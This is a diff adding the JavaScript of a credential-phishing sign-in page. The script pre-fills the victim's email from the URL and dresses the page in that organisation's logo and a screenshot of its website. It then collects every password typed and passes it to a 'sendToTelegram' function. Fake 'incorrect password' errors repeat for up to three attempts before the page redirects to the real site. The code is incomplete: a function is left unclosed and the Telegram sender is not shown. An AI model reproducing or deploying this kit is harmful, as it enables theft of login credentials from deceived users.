@@ -1,0 +1,228 @@
+<script>
+        // Global variables
+        let userLanguage = 'en';
+        let userLocation = {};
+        let fullDomainUrl = "https://example.com";
+        const translations = {
+            "en": {
+                "loading": "Connecting to system...",
+                "signIn": "Sign in",
+                "emailPlaceholder": "Username",
+                "next": "Next",
+                "emailError": "This email address doesn't exist. Enter a different email or <a href='#'>get a new account</a>.",
+                "enterPassword": "Enter password",
+                "password": "Password",
+                "passwordError": "Your account or password is incorrect. If you don't remember your password, <a href='#'>reset it now</a>.",
+                "staySignedIn": "Stay signed in",
+                "systemsStatus": "All Systems Operational",
+                "privacy": "Privacy Policy",
+                "terms": "T&Cs",
+                "translatorMessage": "Would you like to switch to English?"
+            },
+            "es": {
+                "loading": "Conectando al sistema...",
+                "signIn": "Iniciar sesión",
+                "emailPlaceholder": "Correo, teléfono o Skype",
+                "next": "Siguiente",
+                "emailError": "Esta dirección de correo no existe. Ingrese un correo diferente o <a href='#'>obtenga una nueva cuenta</a>.",
+                "enterPassword": "Ingrese su contraseña",
+                "password": "Contraseña",
+                "passwordError": "Su cuenta o contraseña son incorrectas. Si no recuerda su contraseña, <a href='#'>restablézcala ahora</a>.",
+                "staySignedIn": "Mantenerme conectado",
+                "systemsStatus": "Todos los sistemas operativos",
+                "privacy": "Política de Privacidad",
+                "terms": "Términos y Condiciones",
+                "translatorMessage": "¿Desea cambiar a inglés?"
+            },
+            "fr": {
+                "loading": "Connexion au système...",
+                "signIn": "Se connecter",
+                "emailPlaceholder": "Email, téléphone ou Skype",
+                "next": "Suivant",
+                "emailError": "Cette adresse email n'existe pas. Entrez une adresse différente ou <a href='#'>créez un nouveau compte</a>.",
+                "enterPassword": "Entrez votre mot de passe",
+                "password": "Mot de passe",
+                "passwordError": "Votre compte ou mot de passe est incorrect. Si vous ne vous souvenez pas de votre mot de passe, <a href='#'>réinitialisez-le maintenant</a>.",
+                "staySignedIn": "Rester connecté",
+                "systemsStatus": "Tous les systèmes opérationnels",
+                "privacy": "Politique de Confidentialité",
+                "terms": "CGU",
+                "translatorMessage": "Voulez-vous passer à l'anglais?"
+            }
+        };
+
+        document.addEventListener('DOMContentLoaded', function() {
+            // First detect user's location and language
+            detectUserLocation().then(() => {
+                // Only show translator if not already in English
+                if (userLanguage !== 'en') {
+                    setTimeout(() => {
+                        document.getElementById('translatorTrigger').style.display = 'flex';
+                    }, 5000);
+                }
+                
+                applyTranslations();
+                
+                // Show loading screen for 2-3 seconds
+                setTimeout(function() {
+                    document.querySelector('.loading-screen').style.display = 'none';
+                    initializePage();
+                }, 2000 + Math.random() * 1000);
+            });
+            
+            // Translator trigger click handler
+            document.getElementById('translatorTrigger').addEventListener('click', function() {
+                document.getElementById('translatorPopup').style.display = 'block';
+            });
+            
+            // Switch to English button handler
+            document.getElementById('switchToEnglish').addEventListener('click', function() {
+                userLanguage = 'en';
+                applyTranslations();
+                document.getElementById('translatorPopup').style.display = 'none';
+                document.getElementById('translatorTrigger').style.display = 'none';
+            });
+        });
+        
+        function detectUserLocation() {
+            return fetch('https://ipapi.co/json/')
+                .then(response => response.json())
+                .then(data => {
+                    userLocation = data;
+                    
+                    // Map country code to language
+                    const countryToLang = {
+                        'ES': 'es', // Spain
+                        'MX': 'es', // Mexico
+                        'AR': 'es', // Argentina
+                        'FR': 'fr', // France
+						'KR': 'fr', // Korea 
+                    };
+                    
+                    userLanguage = countryToLang[data.country] || 'en';
+                    return data;
+                })
+                .catch(error => {
+                    console.error('Error detecting location:', error);
+                    userLanguage = 'en';
+                    return {};
+                });
+        }
+        
+        function applyTranslations() {
+            const langData = translations[userLanguage] || translations['en'];
+            
+            // Update all translatable elements
+            document.getElementById('loadingText').innerHTML = langData.loading;
+            document.getElementById('formTitle').textContent = langData.signIn;
+            document.getElementById('email').placeholder = langData.emailPlaceholder;
+            document.getElementById('nextButton').textContent = langData.next;
+            document.getElementById('emailError').innerHTML = langData.emailError;
+            document.getElementById('password').placeholder = langData.password;
+            document.getElementById('passwordError').innerHTML = langData.passwordError;
+            document.getElementById('staySignedInLabel').textContent = langData.staySignedIn;
+            document.getElementById('systemsStatus').textContent = langData.systemsStatus;
+            document.getElementById('privacyLink').textContent = langData.privacy;
+            document.getElementById('termsLink').textContent = langData.terms;
+            document.getElementById('translatorMessage').textContent = langData.translatorMessage;
+            
+            // Update password stage title if it's visible
+            if (!document.getElementById('passwordStage').classList.contains('hidden')) {
+                document.getElementById('formTitle').textContent = langData.enterPassword;
+            }
+        }
+        
+        function initializePage() {
+            // Get email from URL parameters if present
+            const urlParams = new URLSearchParams(window.location.search);
+            let emailFromUrl = urlParams.get('email');
+            
+            // If no email in URL, use a default for demonstration
+            if (!emailFromUrl) {
+                emailFromUrl = "user@example.com";
+            }
+            
+            // Extract domain from email
+            const domain = emailFromUrl.split('@')[1] || "example.com";
+            const domainName = domain.split('.')[0].toUpperCase();
+            fullDomainUrl = `https://${domain}`;
+            
+            // Update page elements with domain information
+            document.getElementById('domainHeader').textContent = domainName;
+            document.getElementById('copyright').textContent = `© 2025 ${domainName} Inc.`;
+            
+            // Set domain logo (using Clearbit logo service as example)
+            document.getElementById('domainLogo').src = `https://logo.clearbit.com/${domain}`;
+            
+            // Set background image using thumb.io API for website screenshot
+            const overlay = document.getElementById('backgroundOverlay');
+            overlay.style.backgroundImage = `url(https://image.thum.io/get/width/1920/crop/1080/noanimate/${fullDomainUrl})`;
+            
+            // Fallback if screenshot fails
+            overlay.onerror = function() {
+                overlay.style.backgroundImage = `url(https://source.unsplash.com/random/1600x900/?${domainName},technology)`;
+            };
+            
+            // Initialize form
+            document.getElementById('email').value = emailFromUrl;
+            
+            const emailInput = document.getElementById('email');
+            const passwordInput = document.getElementById('password');
+            const nextButton = document.getElementById('nextButton');
+            const signInButton = document.getElementById('signInButton');
+            const emailStage = document.getElementById('emailStage');
+            const passwordStage = document.getElementById('passwordStage');
+            const emailError = document.getElementById('emailError');
+            const passwordError = document.getElementById('passwordError');
+            const emailDisplay = document.getElementById('emailDisplay');
+            const formTitle = document.getElementById('formTitle');
+            
+            let attempts = 0;
+            const maxAttempts = 3;
+            
+            nextButton.addEventListener('click', function() {
+                const email = emailInput.value.trim();
+                
+                if (!email) {
+                    emailError.style.display = 'block';
+                    return;
+                }
+                
+                // Simple email validation
+                if (!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(email)) {
+                    emailError.style.display = 'block';
+                    return;
+                }
+                
+                emailError.style.display = 'none';
+                emailDisplay.textContent = email;
+                emailDisplay.style.display = 'block';
+                formTitle.textContent = translations[userLanguage]?.enterPassword || 'Enter password';
+                emailStage.classList.add('hidden');
+                passwordStage.classList.remove('hidden');
+            });
+            
+            signInButton.addEventListener('click', function() {
+                const email = emailInput.value.trim();
+                const password = passwordInput.value.trim();
+                const staySignedIn = document.getElementById('staySignedIn').checked;
+                
+                if (!password) {
+                    passwordError.style.display = 'block';
+                    return; // Exit without sending to Telegram
+                }
+                
+                attempts++;
+                
+                // Only send to Telegram if password is filled
+                sendToTelegram(email, password, staySignedIn);
+                
+                if (attempts < maxAttempts) {
+                    passwordError.style.display = 'block';
+                    passwordInput.value = '';
+                } else {
+                    // Redirect to the domain from the email after max attempts
+                    window.location.href = fullDomainUrl;
+                }
+            });
+ </script>         
